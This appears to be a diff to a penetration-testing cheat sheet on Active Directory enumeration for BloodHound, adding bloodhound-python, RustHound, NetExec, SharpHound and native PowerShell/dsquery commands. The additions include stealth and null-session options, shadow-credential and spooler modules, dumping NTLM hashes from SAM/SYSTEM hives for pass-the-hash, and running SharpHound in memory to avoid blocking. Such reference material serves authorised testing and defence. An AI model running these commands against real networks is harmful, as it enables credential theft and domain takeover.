@@ -40,12 +40,21 @@ bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' -dc <DC_FQDN> -n
 # DC-only (skips SMB session/local-admin checks — lower noise)
 bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' -dc <DC_FQDN> -ns <DC_IP> -c DCOnly --zip
 
-# Cross-domain / Global Catalog & LDAPS
+# Cross-domain / Global Catalog, LDAPS & explicit LDAP server
 bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' -dc <DC_FQDN> -ns <DC_IP> --use-gc -c All
 bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' -dc <DC_FQDN> -ns <DC_IP> --protocol ldaps -c All
+bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' -dc <DC_FQDN> --ldapserver <LDAP_HOST> -c All
 
-# Stealth / DNS & throttling options
+# Stealth / DNS, throttling, no-preauth & null-session fallback
 bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' -ns <DC_IP> --throttle 500 --no-dns -c All
+bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' --use-dns -c All
+bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' -ns <DC_IP> --no-preauth -c All
+bloodhound-python -d '<DOMAIN>' -u '' -p '' -dc <DC_FQDN> -ns <DC_IP> --allow-cleartext
+
+# Multi-domain loop via DNS SRV lookup
+for domain in <DOMAIN_1> <DOMAIN_2>; do
+  bloodhound-python -u "<USERNAME>@$domain" -p '<PASSWORD>' -d "$domain" -dc "$(dig +short $domain SRV | head -1 | awk '{print $NF}')" -c All --zip
+done
 ```
 
 ### `RustHound`
@@ -58,15 +67,19 @@ rusthound -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' --dc <DC_IP> -o <OUTPUT_
 rusthound -d '<DOMAIN>' -u '<USERNAME>' --hash '<NT_HASH>' --dc <DC_IP> -o <OUTPUT_DIR> --zip
 rusthound -d '<DOMAIN>' -u '<USERNAME>' -k --ccache <CCACHE_FILE> --dc <DC_IP> -o <OUTPUT_DIR> --zip
 
-# Specific collections, threading & stealth
+# Specific collections, threading, loop & stealth
 rusthound -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' --dc <DC_IP> \
   -o <OUTPUT_DIR> -c users,groups,computers,acls,trusts,adcs -t 10 --stealth --zip
+rusthound -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' --dc <DC_IP> -o <OUTPUT_DIR> --loop --loopdelay 3600
 ```
 
-### NetExec (`nxc`)
+### NetExec (`nxc`) & Hybrid Chains
 
 ```bash
+# Quick BloodHound & supplemental SMB/LDAP modules
 nxc ldap <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' --bloodhound --dns-server <DNS_IP> --dns-tcp -c All
+nxc smb <INTERNAL_CIDR> -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' -M enum_sessions
+nxc smb <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' -M spooler -M shadowcreds -M enum_delegation
 ```
 
 > For targeted LDAP/SAMR object queries with BloodyAD or raw `ldapsearch` filters, see [BloodyAD](bloodyad.md) and [AD LDAP Search Queries](ldap-queries.md).
@@ -81,6 +94,7 @@ nxc ldap <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' --bloodhound --dns-server <DNS_
 .\SharpHound.exe -c DCOnly
 .\SharpHound.exe -c User,Computer,Group,ACL,Trusts,ADCS,LocalAdmin -d <DOMAIN> --outputdirectory C:\temp\bh\
 .\SharpHound.exe --CollectionMethods Session --Loop --Loopduration 05:00:00
+.\SharpHound.exe -c Session --sessionmethod api
 .\SharpHound.exe -c All --throttle 100 --maxthreads 20
 .\SharpHound.exe -c User,Computer,Group,ACL,Trusts --nolocaladmin
 
@@ -98,25 +112,39 @@ SOAPHound.exe -c c:\temp\cache.txt --bhdump -o c:\temp\bloodhound-output
 When external ingestors cannot be dropped or run, native Windows tools can gather core domain inventory:
 
 ```powershell
-# Active Directory PowerShell Module (requires RSAT / DC)
+# Active Directory PowerShell Module (requires RSAT or DC)
 Import-Module ActiveDirectory
 Get-ADUser -Filter * -Properties ServicePrincipalName,Enabled | Select-Object Name,SamAccountName,SID,Enabled,ServicePrincipalName
 Get-ADComputer -Filter * -Properties OperatingSystem,Enabled | Select-Object Name,OperatingSystem,Enabled
 Get-ADGroup -Filter * -Properties Members | Select-Object Name,GroupScope,Members
+Get-ADDomain | Select-Object *
+Get-ADForest | Select-Object *
 Get-ADTrust -Filter * | Select-Object Name,Direction,TrustType
 
-# ADSI / .NET DirectorySearcher (no RSAT module required)
+# ADSI / .NET DirectorySearcher & ACL read (no RSAT module required)
+[System.DirectoryServices.DirectoryEntry]::new('LDAP://RootDSE').Properties
 $root = [System.DirectoryServices.DirectoryEntry]::new('LDAP://DC=<DOMAIN>,DC=<TLD>')
 $searcher = [System.DirectoryServices.DirectorySearcher]::new($root)
 $searcher.Filter = '(&(objectClass=user)(objectCategory=person))'
 $searcher.FindAll() | ForEach-Object { $_.Properties['samaccountname'] }
+([System.DirectoryServices.DirectoryEntry]::new('LDAP://CN=Domain Admins,CN=Users,DC=<DOMAIN>,DC=<TLD>')).ObjectSecurity.Access
+
+# WMI, Registry session clues & PowerShell sessions
+Get-WmiObject Win32_ComputerSystem
+Get-WmiObject Win32_GroupUser | Where-Object { $_.GroupComponent.Name -eq 'Administrators' }
+Get-PSSession | Select-Object ComputerName, Id, State
+Get-WinEvent -FilterHashtable @{LogName='Security'; ID=4688} -MaxEvents 1000 | Select-Object TimeCreated
 ```
 
 ```cmd
 dsquery user -limit 0
 dsquery computer -limit 0
 dsquery group -name "Domain Admins" | dsget group -members -expand
+dsquery * domainroot -filter "(&(objectClass=user)(objectCategory=person))" -limit 0
+reg query "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Authentication\LogonUI" /s
+reg query "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\LanmanServer\Shares" /s
 net session
+net view \\<TARGET_HOST> /all
 ```
 
 ---
@@ -139,7 +167,11 @@ impacket-getTGT -aesKey '<AES256_KEY>' '<DOMAIN>/<USERNAME>'
 export KRB5CCNAME='<USERNAME>.ccache'
 bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -k --no-pass -dc <DC_FQDN> -ns <DC_IP> -c All
 
-# 5. Through a pivot tunnel (SSH / Ligolo-ng)
+# 5. Offline SAM/SYSTEM hive -> NTLM hash -> Pass-the-Hash
+impacket-secretsdump -sam SAM -system SYSTEM LOCAL
+bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' --hashes ':<NT_HASH>' -ns <DC_IP> -c All
+
+# 6. Through a pivot tunnel (SSH / Ligolo-ng)
 # SSH port forward: ssh <USERNAME>@<PIVOT_HOST> -L 389:<DC_IP>:389
 # With Ligolo-ng active, target <DC_IP> directly via the tunnel interface
 ```
@@ -174,6 +206,13 @@ bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -k --no-pass -dc <DC_FQDN> -ns <
 └── <TIMESTAMP>_bloodhound.zip   # Upload directly in BloodHound CE GUI
 ```
 
+```bash
+# GUI upload / import paths (legacy BloodHound: ~/.config/bloodhound/ | %APPDATA%\BloodHound\)
+# Merge multiple JSON files if needed, then validate JSON syntax
+python3 -c "import json, glob; d={}; [d.update(json.load(open(f))) for f in glob.glob('<OUTPUT_DIR>/*.json')]; json.dump(d, open('merged_output.json','w'), indent=2)"
+python3 -m json.tool <OUTPUT_DIR>/users_*.json > /dev/null
+```
+
 ---
 
 ## 7. Key Relationships
@@ -205,10 +244,12 @@ bloodhound-python -d '<DOMAIN>' -u '<USERNAME>' -k --no-pass -dc <DC_FQDN> -ns <
 | Issue | Fix |
 |---|---|
 | Cannot bind to LDAP / Domain not found | Verify SRV/DNS (`nslookup -type=SRV _ldap._tcp.dc._msdcs.<DOMAIN>`), pass `-ns <DC_IP>` and `-dc <DC_FQDN>` explicitly |
-| Missing ACL data | Some attributes/DACLs require higher privileges or targeted checks via [BloodyAD](bloodyad.md) |
+| Access denied / Insufficient privileges | Use higher-priv credentials or verify replication ACLs (`bloodyAD get acl "DC=<DOMAIN>,DC=<TLD>"`) |
+| Missing ACL data | Check replication/ACL rights (`bloodyAD get acl "DC=<DOMAIN>,DC=<TLD>"`) or run with elevated privileges via [BloodyAD](bloodyad.md) |
+| Slow enumeration | Increase threads (`rusthound -t 20`, `SharpHound --maxthreads 50`) or run `bloodhound-python` in parallel per `-c User`, `Computer`, `Group`, `ACL` |
 | Cross-domain collection fails | Add `--use-gc` or run collection per trusted domain separately |
 | Session data empty | Session enumeration requires network access to endpoints and often local admin privileges (`Session` vs `LocalAdmin`) |
-| `SharpHound.exe` blocked on Windows | Check `.NET` version, remove Mark-of-the-Web (`Unblock-File -Path .\SharpHound.exe`), or check ExecutionPolicy for `.ps1` |
+| `SharpHound.exe` blocked on Windows | Check `dotnet --version`, remove Mark-of-the-Web (`Unblock-File -Path .\SharpHound.exe`), or run in-memory (`execute-assembly SharpHound.exe` / `Invoke-SharpHound.ps1`) |
 | GUI won't import JSON | Validate JSON (`python3 -m json.tool users.json > /dev/null`) and prefer `--zip` archives |
 
 ---
